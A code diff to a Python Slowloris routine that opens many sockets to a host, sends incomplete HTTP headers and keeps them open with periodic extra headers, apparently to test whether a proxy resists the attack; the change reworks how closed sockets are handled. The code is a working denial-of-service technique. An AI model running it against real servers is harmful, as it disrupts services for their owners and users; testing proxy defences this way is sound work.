@@ -15,7 +15,6 @@ def run_slowloris():
             s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
             s.settimeout(4)
             s.connect((TARGET_HOST, TARGET_PORT))
-            # Incomplete HTTP request (no final \r\n\r\n)
             s.sendall(b"GET / HTTP/1.1\r\nHost: api.autonlabs.co\r\nUser-Agent: Slowloris-Test\r\n")
             sockets.append((i + 1, s))
             print(f"[Socket #{i + 1}] Connected and sent partial headers")
@@ -27,6 +26,7 @@ def run_slowloris():
         time.sleep(2)
         print(f"--- Tick {(tick + 1) * 2}s ---")
         for idx, s in list(sockets):
+            closed = False
             try:
                 s.sendall(f"X-Keep-Alive-{tick}: {tick}\r\n".encode("latin-1"))
                 s.setblocking(False)
@@ -35,14 +35,17 @@ def run_slowloris():
                     if resp:
                         first_line = resp.split(b"\r\n", 1)[0].decode("latin-1", errors="ignore")
                         print(f"[Socket #{idx}] Proxy defended -> {first_line}")
-                        s.close()
-                        sockets.remove((idx, s))
+                        closed = True
                 except BlockingIOError:
                     pass
-                finally:
+                if not closed:
                     s.setblocking(True)
             except Exception:
                 print(f"[Socket #{idx}] Closed by proxy")
+                closed = True
+
+            if closed:
+                s.close()
                 sockets.remove((idx, s))
 
     for _, s in sockets:
